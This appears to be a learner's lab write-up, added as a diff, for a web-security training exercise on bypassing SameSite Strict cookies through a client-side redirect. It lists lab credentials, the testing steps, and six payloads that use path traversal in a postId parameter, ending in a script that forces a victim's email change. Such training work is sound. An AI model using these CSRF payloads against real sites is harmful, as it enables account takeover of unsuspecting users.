@@ -1,0 +1,46 @@
+Lab #8 - SameSite Strict bypass via client-side redirect
+
+vulnerable parameter - email change functionality
+
+goal - perform a CSRF Attack to change the victim's email address
+
+credentials - wiener:peter
+
+In order for a CSRF attack to happen:
+- a relevant action: email change functionality
+- cookie based session handling: satisfied
+- no unpredictable parameters: satisfied
+
+Testing:
+1. first checking wether the email change endpoint accepts GET request
+as client side redirect is send as a GET request - satisfied
+
+2. 
+- /post/comment leads to a redirect to /post/comment/confirmation?postId=8
+- the response we get from the redirect is a html page in which it is sending
+a get request to /resources/js/commentConfirmationRedirect.js in which a function 
+is called which parameter /post which does a thing window.location= /post/8.
+- if we can manipulate the the parameter postId in the query with where i want to navigate
+we can get the results as the redirect will be second request made so it will seem like 
+same site is making it so we will by bypass the Strict attribute like this.
+
+Payload 1:
+/post/comment/confirmation?postId=8
+
+Payload 2:
+/post/comment/confirmation?postId=my-account
+
+Payload 3:
+/post/comment/confirmation?postId=../my-account 
+-success as .. goes one directory back from /post/account to /account
+
+Payload 4:
+/post/comment/confirmation?postId=../my-account/change-email?email=test2%40test.ca&submit=1
+
+Payload 5:
+/post/comment/confirmation?postId=../my-account/change-email?email=test2%40test.ca%26submit=1
+
+Payload 6:
+<script>
+window.location = "https://0a45007303e629148093038200af007c.web-security-academy.net/post/comment/confirmation?postId=../my-account/change-email?email=test2%40test.ca%26submit=1"
+</script>
